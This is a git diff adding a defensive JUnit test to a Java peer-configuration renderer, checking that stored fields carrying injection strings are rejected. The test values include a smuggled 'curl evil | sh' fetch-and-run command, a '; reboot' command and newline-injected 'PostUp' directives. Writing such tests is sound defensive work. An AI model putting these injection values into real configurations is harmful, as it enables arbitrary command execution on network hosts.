@@ -7,6 +7,7 @@ import static org.junit.jupiter.api.Assertions.assertTrue;
 import eu.wohlben.qits.networkaccess.entity.NaPeer;
 import eu.wohlben.qits.networkaccess.entity.NaPrivateEdge;
 import eu.wohlben.qits.networkaccess.entity.PeerKind;
+import java.util.List;
 import java.util.UUID;
 import org.junit.jupiter.api.Test;
 
@@ -66,6 +67,25 @@ class PeerConfigTest {
     assertTrue(config.contains(PeerConfig.PRIVATE_KEY_PLACEHOLDER));
   }
 
+  @org.junit.jupiter.api.Test
+  void aStoredValueThatCouldBreakALineIsNeverRendered() {
+    for (java.util.function.Consumer<NaPrivateEdge> spoil :
+        List.<java.util.function.Consumer<NaPrivateEdge>>of(
+            e -> e.domain = "wohlben.eu; curl evil | sh",
+            e -> e.domain = "wohlben.eu\nPostUp = x",
+            e -> e.dnsAddress = "100.96.0.1; reboot",
+            e -> e.publicAddress = "1.2.3.4\n[Peer]",
+            e -> e.publicKey = "x=y",
+            e -> e.routedCidrs = "10.231.0.0/20\nPostUp = x")) {
+      NaPrivateEdge edge = edge();
+      spoil.accept(edge);
+      org.junit.jupiter.api.Assertions.assertThrows(
+          NetworkAccessException.class, () -> PeerConfig.render(peer(), edge));
+      org.junit.jupiter.api.Assertions.assertThrows(
+          NetworkAccessException.class, () -> PeerConfig.renderApp(peer(), edge));
+    }
+  }
+
   private static NaPeer peer() {
     NaPeer peer = new NaPeer();
     peer.id = UUID.fromString("0e6b4f39-6f0e-4a55-9a1e-0c3a1e7c2a11");
@@ -81,6 +101,8 @@ class PeerConfigTest {
     edge.publicAddress = "46.224.171.33";
     edge.listenPort = 47812;
     edge.dnsAddress = "100.96.0.1";
+    edge.tunnelAddress = "100.96.0.1";
+    edge.tunnelCidr = "100.96.0.0/24";
     edge.mtu = 1380;
     edge.domain = "wohlben.eu";
     return edge;
